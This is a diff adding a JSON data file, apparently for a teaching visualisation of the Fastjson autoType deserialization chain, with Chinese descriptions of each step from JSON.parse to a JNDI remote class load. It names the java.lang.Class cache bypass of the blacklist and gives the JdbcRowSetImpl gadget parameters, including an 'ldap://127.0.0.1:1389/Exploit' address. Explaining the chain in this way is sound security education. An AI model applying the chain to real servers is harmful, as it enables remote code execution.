@@ -1,0 +1,90 @@
+{
+  "entry": "JSON.parse",
+  "sink": "JNDI Lookup -> 远程类加载",
+  "nodes": [
+    {
+      "id": "n1",
+      "layer": 0,
+      "type": "entry",
+      "title": "HTTP 请求字段进入 parse",
+      "className": "com.alibaba.fastjson.JSON",
+      "method": "parseObject",
+      "desc": "业务代码把用户可控的 JSON 请求体交给 Fastjson。这一步本身无害，但输入可控是漏洞起点。",
+      "params": [
+        {"name": "text", "value": "HTTP 请求体", "desc": "用户可控，包含 @type 即可触发 autoType 解析"},
+        {"name": "@type", "value": "payload 字段", "desc": "目标类名，决定实例化哪个类"}
+      ],
+      "code": "// 入口：业务代码把请求体交给 Fastjson\npublic static Object parseObject(String text) {\n    return JSON.parse(text);\n}\n// text 即 HTTP 请求体（用户可控）\nString text = request.getBody();\nObject o = JSON.parse(text); // ← 进入解析",
+      "next": ["n2"]
+    },
+    {
+      "id": "n2",
+      "layer": 1,
+      "type": "parser",
+      "title": "DefaultJSONParser 识别 @type",
+      "className": "com.alibaba.fastjson.parser.DefaultJSONParser",
+      "method": "parseObject",
+      "desc": "解析器读取字段名，遇到 @type 时记录目标类名，进入类加载与实例化流程。",
+      "params": [
+        {"name": "typeName", "value": "JSON 中 @type 的值", "desc": "攻击者可控的类名"}
+      ],
+      "code": "// DefaultJSONParser 解析对象\nif (key == JSON.DEFAULT_TYPE_KEY) {\n    String typeName = lexer.stringVal();\n    // 依据 typeName 决定加载类\n}",
+      "next": ["n3"]
+    },
+    {
+      "id": "n3",
+      "layer": 2,
+      "type": "check",
+      "title": "checkAutoType 校验",
+      "className": "com.alibaba.fastjson.parser.ParserConfig",
+      "method": "checkAutoType",
+      "desc": "根据版本策略决定放行/拒绝。1.2.25+ 引入黑名单；但 java.lang.Class 可把目标类写入 mappings 缓存，后续命中缓存时跳过黑名单。",
+      "params": [
+        {"name": "typeName", "value": "目标类名", "desc": "如 com.sun.rowset.JdbcRowSetImpl"},
+        {"name": "expectClass", "value": "期望类型", "desc": "决定是否按字段类型校验"}
+      ],
+      "code": "public Class<?> checkAutoType(String typeName, Class<?> expectClass, int features) {\n    if (typeName == null) return null;\n    // 1.2.25+ 黑名单校验\n    if (autoTypeSupport) { /* 允许 */ }\n    else { /* denyList 检查 */ }\n    // 缓存命中可直接返回\n}",
+      "versionNotes": {
+        "<=1.2.24": "默认允许 autoType，无需绕过",
+        "1.2.25-1.2.47": "黑名单可用 java.lang.Class 缓存绕过",
+        ">=1.2.48": "safeMode 与更严格校验，利用受限"
+      },
+      "next": ["n4"]
+    },
+    {
+      "id": "n4",
+      "layer": 3,
+      "type": "gadget",
+      "title": "实例化 JdbcRowSetImpl 并赋值",
+      "className": "com.sun.rowset.JdbcRowSetImpl",
+      "method": "setAutoCommit",
+      "desc": "缓存绕过后加载 JdbcRowSetImpl；当设置 autoCommit=true 时触发 connect()。",
+      "params": [
+        {"name": "dataSourceName", "value": "ldap://127.0.0.1:1389/Exploit", "desc": "JNDI 服务地址"},
+        {"name": "autoCommit", "value": "true", "desc": "触发连接与 lookup"}
+      ],
+      "code": "public void setAutoCommit(boolean autoCommit) throws SQLException {\n    // 触发连接\n    connect();\n    // ...\n}\n\nprivate void connect() throws SQLException {\n    // 使用 dataSourceName 做 JNDI 查询\n}",
+      "next": ["n5"]
+    },
+    {
+      "id": "n5",
+      "layer": 5,
+      "type": "sink",
+      "title": "JNDI Lookup -> 远程类加载",
+      "className": "javax.naming.InitialContext",
+      "method": "lookup",
+      "desc": "最终调用 JNDI lookup，从 LDAP/RMI 获取远程对象/类，完成代码执行。",
+      "params": [
+        {"name": "name", "value": "dataSourceName", "desc": "LDAP/RMI 地址"}
+      ],
+      "code": "InitialContext ctx = new InitialContext();\nObject obj = ctx.lookup(dataSourceName);\n// 远程 codebase 加载类并实例化",
+      "next": []
+    }
+  ],
+  "edges": [
+    {"from": "n1", "to": "n2", "label": "@type"},
+    {"from": "n2", "to": "n3", "label": "check"},
+    {"from": "n3", "to": "n4", "label": "放行/缓存"},
+    {"from": "n4", "to": "n5", "label": "connect/lookup"}
+  ]
+}
